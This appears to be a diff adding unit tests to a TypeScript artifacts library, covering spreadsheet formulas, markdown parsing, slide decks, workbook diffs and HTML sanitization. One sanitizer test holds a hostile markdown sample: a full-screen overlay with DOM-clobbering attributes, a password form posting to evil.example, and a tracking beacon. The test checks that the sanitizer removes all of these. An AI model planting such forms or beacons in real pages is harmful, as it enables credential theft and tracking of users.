@@ -24,6 +24,7 @@ import {
     MJDocViewerController,
     MJSheetViewerController,
     MJSlideDeckController,
+    SanitizeHtmlForInlineHost,
     SanitizeHtmlForSandboxedFrame,
 } from '../dom/index.js';
 
@@ -99,7 +100,7 @@ describe('@memberjunction/artifacts-core L0 engines', () => {
         expect(cells['B4'].DisplayValue).toBe('$300,000');
         expect(cells['B5'].ComputedValue).toBe(150000);
         expect(cells['B6'].ComputedValue).toBe('Beat');
-        expect(cells['C1'].ErrorMessage).toBe('#REF!');
+        expect(cells['C1'].ErrorMessage).toBe('#CIRC!');
 
         const updated = SetWorkbookCellInput(evaluated, 'summary', 'B2', '200000');
         expect(updated.Worksheets[0].Cells['B4'].ComputedValue).toBe(380000);
@@ -296,5 +297,157 @@ describe('@memberjunction/artifacts-core L1 DOM controllers + a11y', () => {
 
         const res = await axe.run(host, { rules: { 'color-contrast': { enabled: false } } });
         expect(res.violations).toEqual([]);
+    });
+
+    it('blocks phishing forms, inline style overlays, DOM clobbering, and tracking beacons in inline docs/slides (H3)', () => {
+        host = document.createElement('div');
+        document.body.appendChild(host);
+
+        const hostilePayload = [
+            '# Safe Heading',
+            '<div style="position:fixed;inset:0;z-index:99999" id="location" name="top">Overlay</div>',
+            '<form action="https://evil.example/steal"><input type="password" name="pw"><button>Login</button></form>',
+            '<img src="https://evil.example/beacon.gif" alt="beacon">',
+        ].join('\n\n');
+
+        const ctrl = new MJDocViewerController({ Markdown: hostilePayload });
+        ctrl.Mount(host);
+        cleanups.push(() => ctrl.Destroy());
+
+        const prose = host.querySelector('.mj-art-doc-prose')!;
+        expect(prose.querySelector('form')).toBeNull();
+        expect(prose.querySelector('input')).toBeNull();
+        expect(prose.querySelector('button')).toBeNull();
+        expect(prose.querySelector('[style]')).toBeNull();
+        expect(prose.querySelector('[id="location"]')).toBeNull();
+        expect(prose.querySelector('[name="top"]')).toBeNull();
+        const img = prose.querySelector('img');
+        expect(img?.getAttribute('src')).toBeNull();
+
+        expect(SanitizeHtmlForInlineHost('<a href="https://example.com">link</a>')).toContain('rel="noopener noreferrer"');
+    });
+
+    it('evaluates 40-cell reverse-ordered formula chains (H4), Excel precedence & quoted sheets (M12), and guards oversized grids (H5)', () => {
+        // Reverse-ordered 40-cell running total (B40..B1)
+        const cells: Record<string, { Value?: number; Formula?: string }> = {};
+        for (let r = 40; r >= 2; r -= 1) {
+            cells[`B${r}`] = { Formula: `=B${r - 1}+1` };
+        }
+        cells['B1'] = { Value: 1 };
+
+        const wb = ParseWorkbookContent({
+            Worksheets: [
+                { SheetID: 's1', Name: 'Main', Rows: [], Columns: [], Cells: cells },
+                {
+                    SheetID: 's2',
+                    Name: 'Q1-Data',
+                    Rows: [],
+                    Columns: [],
+                    Cells: {
+                        A1: { Value: 42 },
+                        A2: { Formula: "='Q1-Data'!A1 + .5 + 1E-5" },
+                        A3: { Formula: '="a"&1+2' },
+                        A4: { Formula: '=-2^2' },
+                        A5: { Formula: '=10-2^2' },
+                        A6: { Formula: '=UNKNOWN_IDENT' },
+                        A7: { Formula: '=A8' },
+                        A8: { Formula: '=A7' },
+                    },
+                },
+            ],
+        });
+        const evaluated = EvaluateWorkbookFormulas(wb);
+        const main = evaluated.Worksheets[0];
+        expect(main.Cells['B40'].ComputedValue).toBe(40);
+        expect(main.Cells['B40'].ErrorMessage).toBeNull();
+
+        const q1 = evaluated.Worksheets[1];
+        expect(q1.Cells['A2'].ComputedValue).toBeCloseTo(42.50001, 5);
+        expect(q1.Cells['A3'].ComputedValue).toBe('a3');
+        expect(q1.Cells['A4'].ComputedValue).toBe(4);
+        expect(q1.Cells['A5'].ComputedValue).toBe(6);
+        expect(q1.Cells['A6'].ErrorMessage).toBe('#NAME?');
+        expect(q1.Cells['A7'].ErrorMessage).toBe('#CIRC!');
+
+        // H5: Untrusted extreme coordinates and massive merge ranges stay bounded & fast
+        const hostileWb = ParseWorkbookContent(
+            JSON.stringify({
+                Worksheets: [
+                    {
+                        SheetID: 'hostile',
+                        Name: 'Hostile',
+                        Cells: { XFD1048576: { Value: 1 }, A1: { Formula: 123 } },
+                        MergeRanges: ['A1:ZZZ999999'],
+                    },
+                ],
+                NamedRanges: [{ Name: 'BadRange' }],
+            }),
+        );
+        const proj = BuildWorksheetGridProjection(hostileWb.Worksheets[0]);
+        expect(proj.RowCount).toBeLessThanOrEqual(500);
+        expect(proj.ColCount).toBeLessThanOrEqual(100);
+        expect(proj.Rows[0].Cells[0].ColSpan).toBe(1);
+    });
+
+    it('handles CommonMark fences (M4), unique slugs (M9), code-fence slides (M11), deleted sheets (M14), and Brand Kit reset (M17)', () => {
+        // M4: 4-backtick fence containing 3-backtick + :::mj-block must stay literal markdown
+        const docWithSample = [
+            '````markdown',
+            '```',
+            ':::mj-block {"BlockID":"sample","Kind":"EntityView","EntityName":"Users"}',
+            ':::',
+            '````',
+        ].join('\n');
+        const parsedDoc = ParseArtifactDoc(docWithSample);
+        expect(parsedDoc.Segments.every((s) => s.Kind === 'markdown')).toBe(true);
+
+        // M9: Duplicate heading slugs never collide (# A, # A, # A-1)
+        const outline = ExtractDocumentOutline('# A\n\n# A\n\n# A-1');
+        expect(outline.map((h) => h.Slug)).toEqual(['a', 'a-1', 'a-1-1']);
+
+        // M11: `---` inside a fenced YAML block must NOT split into a new slide
+        const deck = ParseSlideDeckContent(
+            '# Slide 1\n\n```yaml\n---\nkey: value\n```\n\n---\n\n# Slide 2\nBody',
+        );
+        expect(deck.Slides).toHaveLength(2);
+        expect(deck.Slides[1].Title).toBe('Slide 2');
+
+        // M14: Deleted sheets and case-insensitive cell addresses
+        const wbDiff = ComputeWorkbookDiff(
+            {
+                WorkbookID: 'w',
+                Title: 'T',
+                ActiveSheetID: 's1',
+                Worksheets: [
+                    { SheetID: 's1', Name: 'Keep', Rows: [], Columns: [], Cells: { a1: { Value: 10 } } },
+                    { SheetID: 's2', Name: 'Dropped', Rows: [], Columns: [], Cells: { B2: { Value: 99 } } },
+                ],
+                NamedRanges: [],
+            },
+            {
+                WorkbookID: 'w',
+                Title: 'T',
+                ActiveSheetID: 's1',
+                Worksheets: [
+                    { SheetID: 's1', Name: 'Keep', Rows: [], Columns: [], Cells: { A1: { Value: 10 } } },
+                ],
+                NamedRanges: [],
+            },
+        );
+        expect(wbDiff).toHaveLength(1);
+        expect(wbDiff[0]).toMatchObject({ SheetName: 'Dropped', Address: 'B2', Status: 'removed', OldValue: '99' });
+
+        // M17: Removing a Brand Kit clears stale CSS custom properties
+        host = document.createElement('div');
+        document.body.appendChild(host);
+        const docCtrl = new MJDocViewerController({
+            Markdown: '# Brand Test',
+            BrandKit: { BrandName: 'ICF', PrimaryColor: '#264faf' },
+        });
+        docCtrl.Mount(host);
+        cleanups.push(() => docCtrl.Destroy());
+        expect(docCtrl.RootElement?.style.getPropertyValue('--mj-art-brand-primary')).toBe('#264faf');
+        docCtrl.Update({ BrandKit: null });
+        expect(docCtrl.RootElement?.style.getPropertyValue('--mj-art-brand-primary')).toBe('');
     });
 });
